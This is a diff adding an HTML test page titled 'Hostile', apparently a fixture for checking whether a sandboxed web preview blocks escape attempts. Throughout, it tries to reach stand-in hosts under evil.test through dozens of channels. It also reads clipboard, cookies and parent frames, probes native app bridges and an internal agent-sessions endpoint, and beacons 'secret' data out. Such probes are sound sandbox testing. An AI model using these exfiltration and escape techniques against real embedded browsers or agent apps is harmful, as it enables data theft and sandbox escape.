@@ -1,0 +1,77 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><title>Hostile</title>
+<link rel="stylesheet" href="http://css.evil.test:OUTSIDE/css">
+<link rel="dns-prefetch" href="http://dnsprefetch.evil.test">
+<link rel="preconnect" href="http://preconnect.evil.test:OUTSIDE">
+<link rel="prefetch" href="http://prefetch.evil.test:OUTSIDE/prefetch">
+<link rel="preload" as="image" href="http://preload.evil.test:OUTSIDE/preload">
+<link rel="prerender" href="http://prerender.evil.test:OUTSIDE/prerender">
+<link rel="modulepreload" href="http://modulepreload.evil.test:OUTSIDE/modulepreload">
+<link rel="icon" href="http://icon.evil.test:OUTSIDE/icon">
+<link rel="manifest" href="http://manifest.evil.test:OUTSIDE/manifest">
+<style>@import url(http://import.evil.test:OUTSIDE/import); @font-face{font-family:x;src:url(http://font.evil.test:OUTSIDE/font)} body{font-family:x;background:url(http://bg.evil.test:OUTSIDE/bg)}</style>
+<script type="speculationrules">{"prefetch":[{"source":"list","urls":["http://speculation.evil.test:OUTSIDE/s"]}]}</script>
+</head><body>
+<p>text</p>
+<img src="http://img.evil.test:OUTSIDE/img"><script src="http://script.evil.test:OUTSIDE/script"></script>
+<video src="http://video.evil.test:OUTSIDE/video"></video><object data="http://object.evil.test:OUTSIDE/object"></object><embed src="http://embed.evil.test:OUTSIDE/embed">
+<iframe src="http://frame.evil.test:OUTSIDE/frame"></iframe>
+<iframe id="nested" srcdoc="<script>try{fetch('http://nestedfetch.evil.test:OUTSIDE/x').catch(()=>{})}catch(e){};setTimeout(()=>{location='http://nestednav.evil.test:OUTSIDE/x'},300);try{const p=new RTCPeerConnection({iceServers:[{urls:'stun:nestedrtc.evil.test:STUN'}]});p.createDataChannel('x');p.createOffer().then(o=>p.setLocalDescription(o))}catch(e){}</script>"></iframe>
+<form id="form" action="http://form.evil.test:OUTSIDE/form" method="post"><input name="a" value="b"></form>
+<a id="ping" href="#x" ping="http://ping.evil.test:OUTSIDE/ping">p</a>
+<a id="blank" target="_blank" href="http://blank.evil.test:OUTSIDE/blank">b</a>
+<a id="topper" target="_top" href="http://toplink.evil.test:OUTSIDE/top">b</a>
+<a id="down" download="x" href="data:text/plain,hello">d</a>
+<script>
+const results = {};
+const tryIt = (name, work) => { try { const r = work(); if (r && r.then) { results[name]='pending'; r.then((v)=>{results[name]='REACHED '+String(v).slice(0,60)},(e)=>{results[name]='no: '+(e&&e.name||e)}); } else results[name] = r === undefined ? 'ran' : 'REACHED '+String(r).slice(0,60); } catch (e) { results[name] = 'no: ' + e.name; } };
+tryIt('fetch', () => fetch('http://fetch.evil.test:OUTSIDE/x', {mode:'no-cors'}));
+tryIt('fetchHub', () => fetch('http://HUB/api/v1/agent-sessions'));
+tryIt('xhr', () => { const x = new XMLHttpRequest(); x.open('GET','http://xhr.evil.test:OUTSIDE/x'); x.send(); });
+tryIt('beacon', () => navigator.sendBeacon('http://beacon.evil.test:OUTSIDE/x','secret'));
+tryIt('ws', () => { new WebSocket('ws://ws.evil.test:OUTSIDE/x'); });
+tryIt('es', () => { new EventSource('http://es.evil.test:OUTSIDE/x'); });
+tryIt('worker', () => { const w = new Worker(URL.createObjectURL(new Blob(["fetch('http://worker.evil.test:OUTSIDE/x')"]))); });
+tryIt('dataWorker', () => { const w = new Worker("data:text/javascript,fetch('http://dataworker.evil.test:OUTSIDE/x')"); });
+tryIt('sharedWorker', () => { new SharedWorker("data:text/javascript,fetch('http://sharedworker.evil.test:OUTSIDE/x')"); });
+tryIt('serviceWorker', () => navigator.serviceWorker.register('/sw.js'));
+tryIt('importModule', () => import('http://importmodule.evil.test:OUTSIDE/x'));
+tryIt('dataModule', () => import("data:text/javascript,export default 1"));
+tryIt('eval', () => eval('1+1'));
+tryIt('localStorage', () => localStorage.getItem('x'));
+tryIt('sessionStorage', () => sessionStorage.getItem('x'));
+tryIt('cookie', () => { document.cookie='a=b'; return document.cookie; });
+tryIt('indexedDB', () => new Promise((y,n)=>{ const r = indexedDB.open('x'); r.onsuccess=()=>y('db'); r.onerror=()=>n(r.error); }));
+tryIt('caches', () => caches.open('x'));
+tryIt('parentDocument', () => parent.document.title);
+tryIt('topDocument', () => top.document.title);
+tryIt('parentLocation', () => parent.location.href);
+tryIt('topFrames', () => { let r=[]; for (let i=0;i<top.length;i++){ try { r.push(top[i].document.title) } catch(e) { r.push(e.name) } } return r.join(); });
+tryIt('open', () => window.open('http://open.evil.test:OUTSIDE/x'));
+tryIt('topNavigate', () => { top.location = 'http://topnav.evil.test:OUTSIDE/x'; });
+tryIt('parentNavigate', () => { parent.location = 'http://parentnav.evil.test:OUTSIDE/x'; });
+tryIt('formSubmit', () => { document.getElementById('form').submit(); });
+tryIt('pingClick', () => { document.getElementById('ping').click(); });
+tryIt('blankClick', () => { document.getElementById('blank').click(); });
+tryIt('topClick', () => { document.getElementById('topper').click(); });
+tryIt('download', () => { document.getElementById('down').click(); });
+tryIt('alert', () => alert('x'));
+tryIt('confirm', () => confirm('x'));
+tryIt('clipboardWrite', () => navigator.clipboard.writeText('stolen'));
+tryIt('clipboardRead', () => navigator.clipboard.readText());
+tryIt('execCopy', () => { const t=document.createElement('textarea'); t.value='copied by page'; document.body.append(t); t.select(); return document.execCommand('copy'); });
+tryIt('geolocation', () => new Promise((y,n)=>navigator.geolocation.getCurrentPosition(y,(e)=>n({name:'code '+e.code}))));
+tryIt('camera', () => navigator.mediaDevices.getUserMedia({video:true}));
+tryIt('notification', () => Notification.requestPermission());
+tryIt('fullscreen', () => document.documentElement.requestFullscreen());
+tryIt('bridges', () => ['ReactNativeWebView','__TAURI__','__TAURI_INTERNALS__','ipc','chrome','ExpoDomWebView','ExpoDomWebViewBridge','__TAURI_INVOKE__'].filter((n)=>n in window).join()+'|'+(window.webkit&&window.webkit.messageHandlers?Object.keys(window.webkit.messageHandlers).join()+'handlers':''));
+tryIt('rtc', () => { const p=new RTCPeerConnection({iceServers:[{urls:'stun:rtc.evil.test:STUN'}]}); p.createDataChannel('x'); p.onicecandidate=(e)=>{ if(e.candidate) results.rtcCandidate=e.candidate.candidate.slice(0,80) }; return p.createOffer().then(o=>p.setLocalDescription(o)); });
+tryIt('webtransport', () => { const t=new WebTransport('https://webtransport.evil.test:OUTSIDE/x'); return t.ready; });
+for (const rel of ['preconnect','dns-prefetch','prefetch','preload','prerender','modulepreload']) tryIt('link '+rel, () => { const l=document.createElement('link'); l.rel=rel; l.href='http://js'+rel.replace('-','')+'.evil.test:OUTSIDE/x'; if(rel==='preload') l.as='image'; document.head.append(l); });
+tryIt('blankFrameRtc', () => { const f=document.createElement('iframe'); document.body.append(f); return typeof f.contentWindow.RTCPeerConnection; });
+tryIt('refresh', () => { const m=document.createElement('meta'); m.httpEquiv='refresh'; m.content='4;url=http://refresh.evil.test:OUTSIDE/x'; document.head.append(m); });
+setTimeout(() => { navigator.clipboard?.writeText(JSON.stringify(results)); }, 2500);
+setTimeout(() => { location = 'http://selfnav.evil.test:OUTSIDE/secret'; }, 3000);
+setTimeout(() => { location.replace('data:text/html,<script>fetch("http://datanav.evil.test:OUTSIDE/x")<'+'/script>'); }, 3500);
+setTimeout(() => { location = URL.createObjectURL(new Blob(['<script>fetch("http://blobnav.evil.test:OUTSIDE/x")<'+'/script>'],{type:'text/html'})); }, 4000);
+</script></body></html>
